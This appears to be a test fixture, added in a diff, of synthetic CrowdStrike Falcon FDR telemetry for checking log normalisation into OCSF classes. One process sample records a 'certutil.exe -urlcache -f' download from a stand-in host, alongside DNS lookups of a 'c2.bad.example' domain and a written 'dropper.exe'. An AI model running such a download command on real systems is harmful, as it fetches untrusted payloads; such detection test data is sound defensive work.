@@ -1,0 +1,27 @@
+{
+  "id": "crowdstrike_falcon_edr",
+  "category": "cat3_nested_polymorphic_json",
+  "vendor": "CrowdStrike Falcon FDR",
+  "description": "Multiplexed CrowdStrike Falcon FDR stream across ProcessRollup2, SyntheticProcessRollup2, NetworkConnectIP4, DnsRequest, and PeFileWritten with fractional-epoch string ContextTimeStamp and SHA256 hashes.",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007,
+    4001,
+    4003,
+    1001
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "device.hostname"
+  ],
+  "samples": [
+    "{\"event_simpleName\": \"ProcessRollup2\", \"ContextTimeStamp\": \"1764248400.456\", \"ComputerName\": \"WIN-WKSTN-01\", \"UserName\": \"alice\", \"ImageFileName\": \"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\cmd.exe\", \"CommandLine\": \"cmd.exe /c whoami\", \"RawProcessId\": \"4120\", \"TargetProcessId\": \"128472361001\", \"ParentProcessId\": \"1800\", \"ParentBaseFileName\": \"explorer.exe\", \"SHA256HashData\": \"1cd644b750884906b707419c8f40598c04f1402e4e93cbf4a33f3254846dc870\", \"aid\": \"aid0001\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"SyntheticProcessRollup2\", \"ContextTimeStamp\": \"1764248401.789\", \"ComputerName\": \"WIN-WKSTN-02\", \"UserName\": \"bob\", \"ImageFileName\": \"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\", \"CommandLine\": \"powershell.exe -NoP -Command Get-Date\", \"RawProcessId\": \"5120\", \"TargetProcessId\": \"128472361002\", \"ParentProcessId\": \"1900\", \"ParentBaseFileName\": \"cmd.exe\", \"SHA256HashData\": \"bda9854320005138f08f8968d2c07fddbb3546e8622c9d349ac847b36cce9ab6\", \"aid\": \"aid0002\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"ProcessRollup2\", \"ContextTimeStamp\": \"1764248402.111\", \"ComputerName\": \"WIN-WKSTN-03\", \"UserName\": \"charlie\", \"ImageFileName\": \"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\certutil.exe\", \"CommandLine\": \"certutil.exe -urlcache -f https://cdn.example.com/a.bin\", \"RawProcessId\": \"6120\", \"TargetProcessId\": \"128472361003\", \"ParentProcessId\": \"4120\", \"ParentBaseFileName\": \"cmd.exe\", \"SHA256HashData\": \"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\", \"aid\": \"aid0003\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"NetworkConnectIP4\", \"ContextTimeStamp\": \"1764248403.123\", \"ComputerName\": \"WIN-WKSTN-01\", \"ContextProcessId\": \"128472361001\", \"LocalAddressIP4\": \"10.1.2.3\", \"LocalPort\": \"51234\", \"RemoteAddressIP4\": \"198.51.100.42\", \"RemotePort\": \"443\", \"Protocol\": \"6\", \"aid\": \"aid0001\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"NetworkConnectIP4\", \"ContextTimeStamp\": \"1764248404.234\", \"ComputerName\": \"WIN-WKSTN-02\", \"ContextProcessId\": \"128472361002\", \"LocalAddressIP4\": \"10.1.2.4\", \"LocalPort\": \"52234\", \"RemoteAddressIP4\": \"203.0.113.77\", \"RemotePort\": \"8443\", \"Protocol\": \"6\", \"aid\": \"aid0002\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"DnsRequest\", \"ContextTimeStamp\": \"1764248405.250\", \"ComputerName\": \"WIN-WKSTN-01\", \"ContextProcessId\": \"128472361001\", \"DomainName\": \"cdn.example.com\", \"RequestType\": \"1\", \"IP4Records\": \"198.51.100.42\", \"aid\": \"aid0001\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"DnsRequest\", \"ContextTimeStamp\": \"1764248406.350\", \"ComputerName\": \"WIN-WKSTN-02\", \"ContextProcessId\": \"128472361002\", \"DomainName\": \"c2.bad.example\", \"RequestType\": \"1\", \"IP4Records\": \"203.0.113.77\", \"aid\": \"aid0002\", \"cid\": \"cid0001\"}",
+    "{\"event_simpleName\": \"PeFileWritten\", \"ContextTimeStamp\": \"1764248407.500\", \"ComputerName\": \"WIN-WKSTN-03\", \"ContextProcessId\": \"128472361003\", \"TargetFileName\": \"\\\\Device\\\\HarddiskVolume3\\\\Users\\\\charlie\\\\AppData\\\\Local\\\\Temp\\\\dropper.exe\", \"Size\": \"49152\", \"SHA256HashData\": \"9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08\", \"aid\": \"aid0003\", \"cid\": \"cid0001\"}"
+  ]
+}
